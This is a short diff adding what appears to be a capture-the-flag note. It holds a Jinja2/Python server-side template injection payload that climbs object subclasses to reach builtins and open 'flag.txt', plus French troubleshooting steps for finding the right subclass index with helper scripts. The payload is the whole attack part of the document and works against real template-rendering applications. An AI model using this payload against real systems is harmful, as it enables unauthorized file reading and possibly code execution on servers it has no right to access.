@@ -1,0 +1,8 @@
+{{ [].__class__.mro()[-1].__subclasses__()[166].__init__.__globals__['__builtins__']['open']('flag.txt').read() }}
+
+
+
+si fonctionne pas : run le find_..._.py et modifier le 166 avec le resultat
+si fonctionne toujours pas : injecter le payload get_all... 
+puis modifier la liste du script find... 
+avec le resultat de l'injection
